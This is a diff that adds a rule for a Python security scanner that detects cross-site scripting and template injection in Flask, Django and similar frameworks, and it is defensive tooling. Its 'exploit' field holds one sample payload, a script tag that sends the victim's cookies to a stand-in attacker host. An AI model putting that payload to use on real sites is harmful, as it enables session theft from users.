@@ -1,0 +1,93 @@
+id: PY-XSS-001
+name: Cross-Site Scripting
+language: python
+cwe: CWE-79
+owasp: "A05:2025 Injection"
+severity: High
+severity_reason: Runs script in a victim's browser, but the victim first has to open a crafted link or page.
+kind: taint
+message: "{source} reaches {sink} without HTML escaping."
+sinks:
+  - syntax: return_html
+    evidence: &html '(?i)</?(a|abbr|article|b|blockquote|body|br|button|code|dd|div|dl|dt|em|font|footer|form|h[1-6]|head|header|hr|html|i|iframe|img|input|label|li|link|main|meta|nav|ol|option|p|pre|script|section|select|small|span|strong|style|sub|sup|svg|table|tbody|td|textarea|th|thead|title|tr|u|ul|video)\b[^<]*>'
+  - call: [flask.make_response, make_response]
+    arg: 0
+    evidence: *html
+  - call: [flask.Response, Response, werkzeug.wrappers.Response]
+    arg: 0
+    kw: [response]
+    evidence: *html
+    unless:
+      - {kw: mimetype, names: &plain ["text/plain*", "application/*", "text/csv*", "image/*"]}
+      - {kw: content_type, names: *plain}
+  - call: [django.http.HttpResponse, HttpResponse]
+    arg: 0
+    kw: [content]
+    evidence: *html
+    unless:
+      - {kw: content_type, names: *plain}
+      - {arg: 1, names: *plain}
+  # Django and Tornado responses, and the standard library's web server
+  - call: "*.write"
+    arg: 0
+    receiver: '(?i)(^|[._])(response|resp|self|wfile)$'
+    receiver_required: true
+    evidence: *html
+    evidence_required: true
+  - call: [aiohttp.web.Response, web.Response]
+    kw: [text, body]
+    when:
+      - {kw: content_type, names: ["text/html*"]}
+  - call: [fastapi.responses.HTMLResponse, starlette.responses.HTMLResponse, HTMLResponse]
+    arg: 0
+    kw: [content]
+  - call: [markupsafe.Markup, flask.Markup, Markup, django.utils.safestring.mark_safe, mark_safe]
+    arg: 0
+  - call: [flask.render_template_string, render_template_string]
+    arg: 0
+    kw: [source]
+    ignore_sanitizers: &template [html.escape, markupsafe.escape, flask.escape, escape, bleach.clean]
+    cwe: CWE-1336
+    note: >-
+      The user controls the template itself, so escaping is not enough: {{ 7*7 }} would still
+      be evaluated on the server. Keep the template constant and pass the value as a variable.
+  - call: [jinja2.Template, "*.from_string"]
+    arg: 0
+    kw: [source]
+    sources_only: true
+    ignore_sanitizers: *template
+    cwe: CWE-1336
+    autofix: false
+    note: Load templates from files and pass user data as variables.
+sanitizers:
+  # These protect text and quoted attributes, but not a script or a whole address.
+  - call: [html.escape, markupsafe.escape, flask.escape, escape, django.utils.html.escape]
+    escapes_html: true
+  - call: [django.utils.html.conditional_escape, tornado.escape.xhtml_escape, xhtml_escape, xml.sax.saxutils.escape]
+    escapes_html: true
+  - call: [bleach.clean, nh3.clean]
+    escapes_html: true
+  - call: [django.utils.html.format_html, format_html, urllib.parse.quote, urllib.parse.quote_plus, urllib.parse.urlencode]
+  - call: [int, float, bool, uuid.UUID, UUID, decimal.Decimal, Decimal, len]
+  - guard: allow_list
+  - guard: charset
+    danger: "<>&\"'"
+origins: {local: built, param: built, other: built}
+explanation: >
+  A value is copied into an HTML page as it is. The browser cannot tell the page's
+  own markup from markup that came with the value, so it runs both.
+exploit: >
+  Opening a link with name=<script>fetch('//evil.example/'+document.cookie)</script>
+  runs the attacker's script inside your page, with the victim's session.
+impact: An attacker can steal sessions, act as the victim, or change what the page shows.
+fix: Escape the value for HTML with html.escape(), or render it through a template with autoescape on.
+example_vulnerable: |
+  return f"<p>{name}</p>"
+example_fixed: |
+  return f"<p>{html.escape(name)}</p>"
+autofix:
+  strategy: escape_output
+references:
+  - https://cwe.mitre.org/data/definitions/79.html
+  - https://cheatsheetseries.owasp.org/cheatsheets/Cross_Site_Scripting_Prevention_Cheat_Sheet.html
+  - https://cheatsheetseries.owasp.org/cheatsheets/Server_Side_Template_Injection_Prevention_Cheat_Sheet.html
